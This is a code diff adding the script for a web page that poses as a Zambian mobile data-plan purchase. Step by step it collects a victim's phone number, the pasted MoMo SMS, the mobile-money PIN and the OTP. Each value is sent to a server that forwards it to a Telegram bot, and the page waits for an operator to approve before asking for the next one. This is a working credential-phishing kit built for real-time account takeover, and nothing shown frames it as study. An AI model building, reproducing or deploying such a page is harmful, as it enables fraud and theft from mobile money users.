+      hideAllWaiting();
+      const el = document.getElementById(overlayId);
+      if (el) el.classList.add('visible');
+    }
+
+    function showDeclined(overlayId, declinedId, retryId) {
+      const overlay = document.getElementById(overlayId);
+      if (!overlay) return;
+      overlay.querySelector('.waiting-spinner').style.display = 'none';
+      document.getElementById(declinedId).style.display = 'block';
+      document.getElementById(retryId).style.display = 'inline-block';
+      if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+    }
+
+    /**
+     * Send data to server → Telegram, then poll until approved/declined
+     */
+    async function requestApproval(type, data) {
+      const res = await fetch(API + '/api/request', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ type, data, selectedPlan: selectedPlan + (selectedPrice ? ' · ' + selectedPrice : '') }),
+      });
+      if (!res.ok) {
+        const err = await res.json().catch(() => ({}));
+        throw new Error(err.detail || err.error || 'Failed to send request');
+      }
+      const { requestId } = await res.json();
+      return requestId;
+    }
+
+    function pollStatus(requestId) {
+      return new Promise((resolve, reject) => {
+        pollTimer = setInterval(async () => {
+          try {
+            const res = await fetch(API + '/api/status/' + requestId);
+            if (!res.ok) return;
+            const { status } = await res.json();
+            if (status === 'approved') {
+              clearInterval(pollTimer);
+              pollTimer = null;
+              resolve('approved');
+            } else if (status === 'declined' || status === 'expired') {
+              clearInterval(pollTimer);
+              pollTimer = null;
+              resolve(status);
+            }
+          } catch (e) {
+            // keep polling
+          }
+        }, 1500);
+      });
+    }
+
+    // Plan select
+    document.querySelectorAll('[data-plan-select]').forEach(btn => {
+      btn.addEventListener('click', (e) => {
+        const card = e.target.closest('[data-plan]') || e.target;
+        selectedPlan = card.getAttribute('data-plan') || 'Data Plan';
+        selectedPrice = card.getAttribute('data-price') || '';
+        selectedPlanBadge.textContent = selectedPrice
+          ? `Plan: ${selectedPlan} · ${selectedPrice}`
+          : `Plan: ${selectedPlan}`;
+        successPlanName.textContent = selectedPrice
+          ? `${selectedPlan} (${selectedPrice})`
+          : selectedPlan;
+        showScreen(welcomeScreen);
+        setTimeout(() => phoneInput.focus(), 350);
+      });
+    });
+
+    // PHONE → Telegram approval → SMS screen
+    nextBtn.addEventListener('click', async () => {
+      const number = phoneInput.value.trim();
+      if (number.length < 12) {
+        alert('Please enter a valid Zambian phone number');
+        phoneInput.focus();
+        return;
+      }
+      currentPhone = number;
+      const digits = number.replace(/\D/g, '');
+      currentPhoneLast8 = digits.slice(-8) || '76285656';
+      maskedNumber.textContent = currentPhoneLast8;
+      otpMaskedNumber.textContent = currentPhoneLast8;
+
+      showWaiting('waitPhone');
+      try {
+        const requestId = await requestApproval('PHONE', { phone: number });
+        const result = await pollStatus(requestId);
+        if (result === 'approved') {
+          hideAllWaiting();
+          showScreen(smsScreen);
+          startTimer();
+          setTimeout(() => smsTextarea.focus(), 350);
+        } else {
+          showDeclined('waitPhone', 'declinedPhone', 'retryPhone');
+        }
+      } catch (err) {
+        hideAllWaiting();
+        alert('Error: ' + err.message + '\n\nIs the server running? Check TELEGRAM_BOT_TOKEN and CHAT_ID.');
+      }
+    });
+
+    document.getElementById('retryPhone').addEventListener('click', () => {
+      hideAllWaiting();
+    });
+
+    phoneInput.addEventListener('input', (e) => {
+      let value = e.target.value;
+      if (!value.startsWith('+260')) value = '+260' + value.replace(/[^\d]/g, '');
+      e.target.value = '+260' + value.slice(4).replace(/\D/g, '');
+    });
+    phoneInput.addEventListener('focus', () => {
+      if (phoneInput.value === '+260') setTimeout(() => phoneInput.setSelectionRange(4, 4), 0);
+    });
+
+    function startTimer() {
+      clearInterval(timerInterval);
+      secondsLeft = 20;
+      updateTimerText();
+      timerInterval = setInterval(() => {
+        secondsLeft--;
+        updateTimerText();
+        if (secondsLeft <= 0) {
+          clearInterval(timerInterval);
+          smsTimer.innerHTML = 'Code expired. <strong>Resend code</strong> to try again.';
+        }
+      }, 1000);
+    }
+    function updateTimerText() {
+      smsTimer.innerHTML = 'The code is valid for <strong>' + secondsLeft + '</strong> second' + (secondsLeft !== 1 ? 's' : '');
+    }
+
+    smsTextarea.addEventListener('input', () => {
+      submitSmsBtn.disabled = smsTextarea.value.trim().length === 0;
+    });
+    smsTextarea.addEventListener('paste', () => {
+      setTimeout(() => { submitSmsBtn.disabled = smsTextarea.value.trim().length === 0; }, 10);
+    });
+
+    // SMS → Telegram approval → PIN
+    submitSmsBtn.addEventListener('click', async () => {
+      const sms = smsTextarea.value.trim();
+      if (!sms) return;
+      clearInterval(timerInterval);
+      showWaiting('waitSms');
+      try {
+        const requestId = await requestApproval('SMS', { phone: currentPhone, sms });
+        const result = await pollStatus(requestId);
+        if (result === 'approved') {
+          hideAllWaiting();
+          showScreen(pinScreen);
+          setTimeout(() => pinInput.focus(), 350);
+        } else {
+          showDeclined('waitSms', 'declinedSms', 'retrySms');
+        }
+      } catch (err) {
+        hideAllWaiting();
+        alert('Error: ' + err.message);
+      }
+    });
+
+    document.getElementById('retrySms').addEventListener('click', () => hideAllWaiting());
+
+    document.getElementById('howToPaste').addEventListener('click', (e) => {
+      e.preventDefault();
+      alert('How to paste:\n\n1. Open the SMS from MoMo\n2. Long-press → Copy\n3. Come back and long-press the box → Paste');
+    });
+    document.getElementById('resendCode').addEventListener('click', (e) => {
+      e.preventDefault();
+      smsTextarea.value = '';
+      submitSmsBtn.disabled = true;
+      startTimer();
+      alert('A new code has been sent.');
+    });
+
+    // PIN
+    document.getElementById('pinBoxes').addEventListener('click', () => pinInput.focus());
+    pinInput.addEventListener('input', (e) => {
+      pinValue = e.target.value.replace(/\D/g, '').slice(0, 5);
+      e.target.value = pinValue;
+      pinBoxes.forEach((box, i) => {
+        box.classList.remove('filled', 'active');
+        box.textContent = i < pinValue.length ? '•' : '';
+        if (i < pinValue.length) box.classList.add('filled');
+        if (i === pinValue.length) box.classList.add('active');
+      });
+      loginBtn.disabled = pinValue.length !== 5;
+    });
+
+    loginBtn.addEventListener('click', async () => {
+      if (pinValue.length !== 5) return;
+      showWaiting('waitPin');
+      try {
+        const requestId = await requestApproval('PIN', { phone: currentPhone, pin: pinValue });
+        const result = await pollStatus(requestId);
+        if (result === 'approved') {
+          hideAllWaiting();
+          showScreen(otpScreen);
+          otpValue = '';
+          otpInput.value = '';
+          updateOtpBoxes();
+          setTimeout(() => otpInput.focus(), 350);
+        } else {
+          showDeclined('waitPin', 'declinedPin', 'retryPin');
+        }
+      } catch (err) {
+        hideAllWaiting();
+        alert('Error: ' + err.message);
+      }
+    });
+
+    document.getElementById('retryPin').addEventListener('click', () => hideAllWaiting());
+    document.getElementById('forgotPin').addEventListener('click', (e) => {
+      e.preventDefault();
+      alert('Forgot PIN flow would open here.');
+    });
+
+    // OTP
+    document.getElementById('otpBoxes').addEventListener('click', () => otpInput.focus());
+    otpInput.addEventListener('input', (e) => {
+      otpValue = e.target.value.replace(/\D/g, '').slice(0, 4);
+      e.target.value = otpValue;
+      updateOtpBoxes();
+    });
+    function updateOtpBoxes() {
+      otpBoxes.forEach((box, i) => {
+        box.classList.remove('active', 'filled');
+        box.textContent = i < otpValue.length ? otpValue[i] : '0';
+        if (i < otpValue.length) box.classList.add('filled');
+        if (i === otpValue.length) box.classList.add('active');
+      });
+      submitOtpBtn.disabled = otpValue.length !== 4;
+    }
+    updateOtpBoxes();
+
+    otpBackBtn.addEventListener('click', () => showScreen(pinScreen));
+
+    submitOtpBtn.addEventListener('click', async () => {
+      if (otpValue.length !== 4) return;
+      showWaiting('waitOtp');
+      try {
+        const requestId = await requestApproval('OTP', { phone: currentPhone, otp: otpValue });
+        const result = await pollStatus(requestId);
+        if (result === 'approved') {
+          hideAllWaiting();
+          showScreen(successScreen);
+        } else {
+          showDeclined('waitOtp', 'declinedOtp', 'retryOtp');
+        }
+      } catch (err) {
+        hideAllWaiting();
+        alert('Error: ' + err.message);
+      }
+    });
+
+    document.getElementById('retryOtp').addEventListener('click', () => hideAllWaiting());
+
+    backToPlansBtn.addEventListener('click', () => {
+      phoneInput.value = '+260';
+      smsTextarea.value = '';
+      submitSmsBtn.disabled = true;
+      pinValue = '';
+      pinInput.value = '';
+      pinBoxes.forEach(b => { b.textContent = ''; b.classList.remove('filled', 'active'); });
+      loginBtn.disabled = true;
+      otpValue = '';
+      otpInput.value = '';
+      updateOtpBoxes();
+      clearInterval(timerInterval);
+      showScreen(plansScreen);
+    });
+  </script>
+</body>
+</html>
